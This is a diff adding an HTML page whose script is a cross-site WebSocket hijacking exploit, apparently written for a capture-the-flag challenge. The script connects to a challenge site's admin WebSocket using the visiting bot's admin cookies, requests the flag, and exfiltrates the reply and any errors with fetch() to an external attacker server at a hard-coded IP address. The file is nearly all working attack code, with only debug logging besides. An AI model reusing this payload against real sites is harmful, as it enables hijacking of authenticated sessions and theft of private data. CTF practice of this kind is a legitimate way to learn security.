@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <script>
+        console.log("1111111111\n");
+        // Adjust the target URL to the main site or your local docker container
+        const targetWS = "ws://ce441-web.spchallenge.ir:8080/admin/ws";
+        const attackerServer = "http://185.205.203.123:1205/r/7d5f6309c0a3417f818f87faa1dc6ccb";
+
+        try {
+            const ws = new WebSocket(targetWS);
+
+            console.log("2222222222\n");
+
+            ws.onopen = function() {
+
+                console.log("333333333\n");
+
+                // Once connected (with the bot's admin cookies), request the flag
+                ws.send("flag");
+            };
+
+            console.log("44444444\n");
+        }
+        catch(err) {
+            fetch(attackerServer + "?data=" + encodeURIComponent(err));
+        }
+        ws.onmessage = function(event) {
+
+            console.log("5555555\n");
+
+            // Exfiltrate the received flag to your server
+            fetch(attackerServer + "?data=" + encodeURIComponent(event.data));
+        };
+
+        console.log("6666666666\n");
+
+    </script>
+</body>
+</html>
